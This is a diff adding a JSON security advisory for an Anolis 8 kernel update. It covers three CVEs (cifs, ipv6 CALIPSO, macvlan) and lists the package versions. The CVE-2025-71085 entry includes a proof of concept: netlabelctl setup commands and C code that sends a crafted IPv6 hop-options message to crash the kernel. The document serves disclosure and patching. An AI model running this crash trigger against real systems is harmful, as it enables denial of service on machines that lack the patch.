@@ -1,0 +1,145 @@
+{
+  "id": "ANSA-2026:0315",
+  "title": "ANSA-2026:0315: kernel  security update (Moderate)",
+  "product": "Anolis 8",
+  "issued": "2026-03-13",
+  "updated": "2026-03-13 14:40:47",
+  "severity": "Moderate",
+  "description": "Package updates are available for Anolis 8 that fix the following vulnerabilities:\n\nCVE-2022-50856:\nIn the Linux kernel, the following vulnerability has been resolved:\ncifs: Fix xid leak in cifs_ses_add_channel()\nBefore return, should free the xid, otherwise, the\nxid will be leaked.\n\nCVE-2025-71085:\nIn the Linux kernel, the following vulnerability has been resolved:\nipv6: BUG() in pskb_expand_head() as part of calipso_skbuff_setattr()\nThere exists a kernel oops caused by a BUG_ON(nhead \u003c 0) at\nnet/core/skbuff.c:2232 in pskb_expand_head().\nThis bug is triggered as part of the calipso_skbuff_setattr()\nroutine when skb_cow() is passed headroom \u003e INT_MAX\n(i.e. (int)(skb_headroom(skb) + len_delta) \u003c 0).\nThe root cause of the bug is due to an implicit integer cast in\n__skb_cow(). The check (headroom \u003e skb_headroom(skb)) is meant to ensure\nthat delta = headroom - skb_headroom(skb) is never negative, otherwise\nwe will trigger a BUG_ON in pskb_expand_head(). However, if\nheadroom \u003e INT_MAX and delta \u003c= -NET_SKB_PAD, the check passes, delta\nbecomes negative, and pskb_expand_head() is passed a negative value for\nnhead.\nFix the trigger condition in calipso_skbuff_setattr(). Avoid passing\n\"negative\" headroom sizes to skb_cow() within calipso_skbuff_setattr()\nby only using skb_cow() to grow headroom.\nPoC:\nUsing `netlabelctl` tool:\nnetlabelctl map del default\nnetlabelctl calipso add pass doi:7\nnetlabelctl map add default address:0::1/128 protocol:calipso,7\nThen run the following PoC:\nint fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_UDP);\n// setup msghdr\nint cmsg_size = 2;\nint cmsg_len = 0x60;\nstruct msghdr msg;\nstruct sockaddr_in6 dest_addr;\nstruct cmsghdr * cmsg = (struct cmsghdr *) calloc(1,\nsizeof(struct cmsghdr) + cmsg_len);\nmsg.msg_name = \u0026dest_addr;\nmsg.msg_namelen = sizeof(dest_addr);\nmsg.msg_iov = NULL;\nmsg.msg_iovlen = 0;\nmsg.msg_control = cmsg;\nmsg.msg_controllen = cmsg_len;\nmsg.msg_flags = 0;\n// setup sockaddr\ndest_addr.sin6_family = AF_INET6;\ndest_addr.sin6_port = htons(31337);\ndest_addr.sin6_flowinfo = htonl(31337);\ndest_addr.sin6_addr = in6addr_loopback;\ndest_addr.sin6_scope_id = 31337;\n// setup cmsghdr\ncmsg-\u003ecmsg_len = cmsg_len;\ncmsg-\u003ecmsg_level = IPPROTO_IPV6;\ncmsg-\u003ecmsg_type = IPV6_HOPOPTS;\nchar * hop_hdr = (char *)cmsg + sizeof(struct cmsghdr);\nhop_hdr[1] = 0x9; //set hop size - (0x9 + 1) * 8 = 80\nsendmsg(fd, \u0026msg, 0);\n\nCVE-2026-23001:\nIn the Linux kernel, the following vulnerability has been resolved:\nmacvlan: fix possible UAF in macvlan_forward_source()\nAdd RCU protection on (struct macvlan_source_entry)-\u003evlan.\nWhenever macvlan_hash_del_source() is called, we must clear\nentry-\u003evlan pointer before RCU grace period starts.\nThis allows macvlan_forward_source() to skip over\nentries queued for freeing.\nNote that macvlan_dev are already RCU protected, as they\nare embedded in a standard netdev (netdev_priv(ndev)).\nhttps: //lore.kernel.org/netdev/695fb1e8.050a0220.1c677c.039f.GAE@google.com/T/#u\n  ",
+  "cves": [
+    {
+      "id": "CVE-2022-50856",
+      "cvss3": "3.3/CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:L"
+    },
+    {
+      "id": "CVE-2025-71085",
+      "cvss3": "7.5/CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+    },
+    {
+      "id": "CVE-2026-23001",
+      "cvss3": "7.8/CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H"
+    }
+  ],
+  "packages": [
+    {
+      "name": "bpftool",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-abi-stablelists",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-core",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-cross-headers",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-debug",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-debug-core",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-debug-devel",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-debug-modules",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-debug-modules-extra",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-devel",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-doc",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-headers",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-modules",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-modules-extra",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-tools",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-tools-libs",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "kernel-tools-libs-devel",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "perf",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    },
+    {
+      "name": "python3-perf",
+      "epoch": "0",
+      "version": "4.18.0",
+      "release": "553.111.1.0.1.an8"
+    }
+  ]
+}
